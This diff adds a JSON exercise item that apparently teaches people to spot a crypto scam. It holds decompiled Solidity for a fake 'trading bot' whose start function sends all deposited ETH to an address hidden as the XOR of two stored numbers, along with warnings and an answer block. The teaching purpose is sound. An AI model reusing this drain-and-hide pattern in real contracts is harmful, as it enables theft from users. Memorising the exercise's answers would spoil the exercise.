@@ -1,0 +1,31 @@
+{
+ "address": "0x07adc6b34eb291aa4ca6418cdf21204a46363b79",
+ "title": "The trading bot",
+ "case": 2,
+ "what": "In January 2024 somebody asked in public whether this “trading bot” from a video was a scam.",
+ "know": "It is a trap. The start button sends all ETH in the contract to a hidden address. There is no trading in it. Never put money into such a program.",
+ "mark": {
+  "file": "Main.sol",
+  "text": "payable(receiver).transfer(address(this).balance);",
+  "why": "The start button ends here: everything goes to an address that is hidden in two stored numbers."
+ },
+ "try": {
+  "say": "Send it back instead",
+  "from": "payable(receiver).transfer(address(this).balance);",
+  "to": "payable(msg.sender).transfer(address(this).balance);"
+ },
+ "answer": {
+  "address": "0x07adc6b34eb291aa4ca6418cdf21204a46363b79",
+  "compiler": "0.8.22",
+  "contract": "Main.sol:FakeTradingBot",
+  "sources": {
+   "Main.sol": "// SPDX-License-Identifier: UNLICENSED\npragma solidity 0.8.22;\n\n// WARNING. What happens to the money that is sent in:\n// Whoever calls StartNative() sends the whole ETH balance of this contract, with the ETH of the same\n// call, to a fixed address. That address is written nowhere in the open: it is the XOR of two stored\n// numbers that look like hashes. There is no trading. The owner's Withdraw() can only\n// return what is still here, and after StartNative() nothing is.\n//\n// This text was written back from the deployed bytecode. It is not the maker's own file.\n// Nearly the same text, with other names and numbers, stands in several public questions about this kind of trap.\n// The names of the six public functions fit their ids and come from public lists of function names.\n// Names marked \"guess\" were chosen by us.\n\n// The outside contract that is told about every copy that is made and every start. Name of the interface: guess.\n// The names of its functions fit the ids of the calls. The names of the arguments are guesses.\ninterface IStartListener {\n    // Called once, when this contract is made.\n    function createContract(address newContract) external;\n\n    // Called by StartNative() before the money leaves.\n    function createStart(address caller, address receiver, address token, uint256 amount) external;\n}\n\n// Name of the contract: guess.\ncontract FakeTradingBot {\n    address private _owner; // slot 0\n    mapping(address => uint256) private _unused; // slot 1. The code never uses it, its type is a guess.\n    uint256 private threshold = 1 ether; // slot 2, never read. Name: guess.\n    uint256 private keyPrice = 0.025 ether; // slot 3, only used by Key(). Name: guess.\n    bool private tradingEnabled = false; // slot 4, cleared by Stop() and never read. Name: guess.\n    uint256 private tradeBalanceETH; // slot 5, never read. Name: guess.\n    uint256 private tradeBalancePercent; // slot 6, never read. Name: guess.\n\n    // Four stored numbers that look like hashes (names: guesses). Two and two of them hide an address.\n    // They got their values when the contract was made. They are not in the deployed code, and we leave them out.\n    // Anybody can read them in the contract's storage, slots 7 to 10. Without them the constructor fails, so this\n    // text cannot be put on a chain as it is.\n    bytes32 private listenerPartA; // slot 7\n    bytes32 private listenerPartB; // slot 8\n    bytes32 private receiverPartA; // slot 9\n    bytes32 private receiverPartB; // slot 10, holds the same number as slot 8\n\n    // The constructor is not part of the deployed code. With the four numbers filled in, this one compiles to\n    // the same bytes as the transaction that made the contract.\n    constructor() {\n        _owner = msg.sender;\n        address listener = _uncover(listenerPartA, listenerPartB);\n        IStartListener(listener).createContract(address(this));\n    }\n\n    // Name: guess. The error text is in the bytecode.\n    modifier onlyOwner() {\n        require(msg.sender == _owner, \"Ownable: caller is not the owner\");\n        _;\n    }\n\n    // The trick: two harmless looking numbers become an address. Name: guess.\n    function _uncover(bytes32 partA, bytes32 partB) internal pure returns (address) {\n        return address(uint160(uint256(partA) ^ uint256(partB)));\n    }\n\n    // Reports the start to the outside contract, then sends everything to the hidden receiver. Name: guess.\n    function _sendEverythingToHiddenReceiver() internal {\n        address receiver = _uncover(receiverPartA, receiverPartB);\n        address listener = _uncover(listenerPartA, listenerPartB);\n        IStartListener(listener).createStart(msg.sender, receiver, address(0), address(this).balance);\n        payable(receiver).transfer(address(this).balance);\n    }\n\n    // Anybody can call it. Takes ETH and passes on the whole balance, see above.\n    function StartNative() public payable {\n        _sendEverythingToHiddenReceiver();\n    }\n\n    // Stores a number that nothing reads. Anybody can call it.\n    function SetTradeBalanceETH(uint256 amount) public {\n        tradeBalanceETH = amount;\n    }\n\n    // Stores a number that nothing reads. Anybody can call it.\n    function SetTradeBalancePERCENT(uint256 percent) public {\n        tradeBalancePercent = percent;\n    }\n\n    // Clears a flag that nothing reads. It stops nothing, and anybody can call it.\n    function Stop() public {\n        tradingEnabled = false;\n    }\n\n    // Sends what is left in the contract to the owner.\n    function Withdraw() external onlyOwner {\n        _withdraw();\n    }\n\n    // The ETH balance of the owner's own account minus slot 3 (0.025 ETH). Has nothing to do with a key.\n    function Key() public view returns (uint256) {\n        uint256 rest = address(_owner).balance - keyPrice;\n        return rest;\n    }\n\n    // Asks for the owner a second time. Name: guess.\n    function _withdraw() internal onlyOwner {\n        payable(msg.sender).transfer(address(this).balance);\n    }\n\n    // Takes plain ETH transfers without doing anything.\n    receive() external payable {}\n}\n"
+  },
+  "settings": {
+   "optimizer": {
+    "enabled": true,
+    "runs": 200
+   }
+  }
+ }
+}
